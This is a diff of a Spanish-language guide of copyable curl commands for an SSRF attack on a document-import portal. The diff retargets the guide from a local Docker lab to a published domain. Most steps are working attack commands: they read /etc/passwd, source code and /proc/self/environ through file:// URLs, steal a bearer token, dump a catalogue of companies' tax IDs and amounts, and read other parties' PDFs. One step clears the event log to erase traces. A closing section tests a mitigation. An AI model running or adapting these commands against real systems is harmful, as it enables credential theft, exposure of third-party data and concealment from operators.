@@ -1,44 +1,38 @@
 # Comandos APB - Reproducir el ataque SSRF documental
 
-Guia de comandos copiables para ejecutar el ataque completo en el laboratorio local.
+Guia de comandos copiables para ejecutar el ataque completo contra el entorno publicado de laboratorio.
 
-> Ejecutar solo contra este lab en `localhost`. No usar estos comandos contra sistemas de terceros.
+> Ejecutar solo contra entornos propios o expresamente autorizados. En esta guia el objetivo es el despliegue de demo en `http://cargascomprobantes.dvg.com.ar`.
 
 ## Requisitos
 
 ```bash
-docker --version
-docker compose version
 curl --version
 jq --version
 ```
 
-## 0. Levantar el lab vulnerable limpio
+Configurar la URL objetivo:
 
 ```bash
-docker compose down --remove-orphans
-rm -rf web-app/storage/comprobantes/importados
-find web-app/storage/comprobantes -name .DS_Store -delete
-docker compose up --build -d
-docker compose ps
+export BASE_URL='http://cargascomprobantes.dvg.com.ar'
 ```
 
 Comprobacion rapida:
 
 ```bash
-curl -s http://localhost:3000/config | jq .
+curl -s "${BASE_URL}/config" | jq .
 ```
 
 El portal queda en:
 
 ```text
-http://localhost:3000
+http://cargascomprobantes.dvg.com.ar
 ```
 
 ## 1. Importacion legitima
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"http://proveedor-digital.com:5000/factura123.pdf","razonSocial":"Andina Obras S.A.","cuit":"30-71234567-1","tipoComprobante":"Factura A","puntoVenta":"0001","numero":"00012345","fechaEmision":"2026-06-24"}' \
   | tee /tmp/dvg-01-import-legitimo.json \
@@ -58,7 +52,7 @@ fi
 ## 2. Confirmar que el catalogo no esta abierto
 
 ```bash
-curl -i 'http://localhost:3000/api/documentos?limit=1'
+curl -i "${BASE_URL}/api/documentos?limit=1"
 ```
 
 Resultado esperado:
@@ -71,7 +65,7 @@ WWW-Authenticate: Bearer realm="catalogo-documental"
 ## 3. Probar lectura local con file://
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"file:///etc/passwd","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
   | jq -r '.documento.vistaPrevia' \
@@ -81,7 +75,7 @@ curl -s -X POST http://localhost:3000/import-document \
 Leer datos del contenedor:
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"file:///etc/hosts","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
   | jq -r '.documento.vistaPrevia'
@@ -90,7 +84,7 @@ curl -s -X POST http://localhost:3000/import-document \
 ## 4. Leer codigo fuente y descubrir el catalogo
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"file:///app/server.js","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
   | tee /tmp/dvg-02-server-js.json \
@@ -103,7 +97,7 @@ Punto importante: el codigo muestra que `/api/documentos` existe, pero esta prot
 ## 5. Robar el token del entorno del proceso web
 
 ```bash
-TOKEN=$(curl -s -X POST http://localhost:3000/import-document \
+TOKEN=$(curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"file:///proc/self/environ","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}' \
   | tee /tmp/dvg-03-environ.json \
@@ -124,7 +118,7 @@ echo "$TOKEN"
 
 ```bash
 curl -s -H "Authorization: Bearer $TOKEN" \
-  'http://localhost:3000/api/documentos?limit=25' \
+  "${BASE_URL}/api/documentos?limit=25" \
   | tee /tmp/dvg-04-catalogo.json \
   | jq -r '.documentos[] | select(.storage_path | contains("/importados/") | not) | [.document_type,.issuer_name,.issuer_cuit,.recipient_name,.recipient_cuit,.amount,.storage_path] | @tsv'
 ```
@@ -139,7 +133,7 @@ echo "$DOC_PATH"
 ## 7. Leer un PDF ajeno por file://
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data "{\"url\":\"file://$DOC_PATH\",\"razonSocial\":\"DVG Servicios SRL\",\"cuit\":\"30-71035868-7\",\"tipoComprobante\":\"Factura A\"}" \
   | tee /tmp/dvg-05-pdf-ajeno.json \
@@ -157,7 +151,7 @@ vistaPrevia: Documento recibido desde el origen...
 ## 8. Ver evidencia en operaciones
 
 ```bash
-curl -s http://localhost:3000/events \
+curl -s "${BASE_URL}/events" \
   | tee /tmp/dvg-06-events.json \
   | jq '.events | length, .[0]'
 ```
@@ -165,29 +159,24 @@ curl -s http://localhost:3000/events \
 Abrir la consola:
 
 ```text
-http://localhost:3000/ops
+http://cargascomprobantes.dvg.com.ar/ops
 ```
 
 ## 9. Borrar huellas del panel en memoria
 
 ```bash
-curl -s -X POST http://localhost:3000/events/clear | jq .
-curl -s http://localhost:3000/events | jq '.events | length'
+curl -s -X POST "${BASE_URL}/events/clear" | jq .
+curl -s "${BASE_URL}/events" | jq '.events | length'
 ```
 
 ## 10. Probar mitigacion
 
-Levantar en modo estricto:
-
-```bash
-docker compose down --remove-orphans
-DOCUMENT_IMPORT_STRICT_MODE=true docker compose up --build -d
-```
+Esta seccion aplica cuando el despliegue ya fue levantado en modo estricto.
 
 `file://` debe quedar bloqueado:
 
 ```bash
-curl -i -X POST http://localhost:3000/import-document \
+curl -i -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"file:///proc/self/environ","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}'
 ```
@@ -201,7 +190,7 @@ HTTP/1.1 403 Forbidden
 Loopback tambien debe quedar bloqueado:
 
 ```bash
-curl -i -X POST http://localhost:3000/import-document \
+curl -i -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"http://127.0.0.1:3000/api/documentos?limit=1","razonSocial":"DVG Servicios SRL","cuit":"30-71035868-7","tipoComprobante":"Factura A"}'
 ```
@@ -215,36 +204,16 @@ HTTP/1.1 403 Forbidden
 El proveedor homologado sigue funcionando con respuesta controlada:
 
 ```bash
-curl -s -X POST http://localhost:3000/import-document \
+curl -s -X POST "${BASE_URL}/import-document" \
   -H 'Content-Type: application/json' \
   --data '{"url":"http://proveedor-digital.com:5000/factura123.pdf","razonSocial":"Andina Obras S.A.","cuit":"30-71234567-1","tipoComprobante":"Factura A"}' \
   | jq '{status, documento}'
 ```
 
-## 11. Dejar el lab listo para demo vulnerable
+## 11. Verificacion final del entorno publicado
 
 ```bash
-docker compose down --remove-orphans
-rm -rf web-app/storage/comprobantes/importados
-find web-app/storage/comprobantes -name .DS_Store -delete
-docker compose up --build -d
-docker compose ps
-```
-
-Verificacion final:
-
-```bash
-docker exec dvg-db psql -U dvg_app -d dvg_sgd -tAc 'select count(*) from documents;'
-find web-app/storage/comprobantes -type f -name '*.pdf' | wc -l
-curl -s -o /tmp/dvg-noauth.json -w '%{http_code}\n' 'http://localhost:3000/api/documentos?limit=1'
+curl -s -o /tmp/dvg-noauth.json -w '%{http_code}\n' "${BASE_URL}/api/documentos?limit=1"
 cat /tmp/dvg-noauth.json
-```
-
-Valores esperados:
-
-```text
-300
-300
-401
-{"error":"credenciales_requeridas","message":"No se pudo validar la sesion de consulta documental"}
+curl -s "${BASE_URL}/events" | jq '.events | length'
 ```
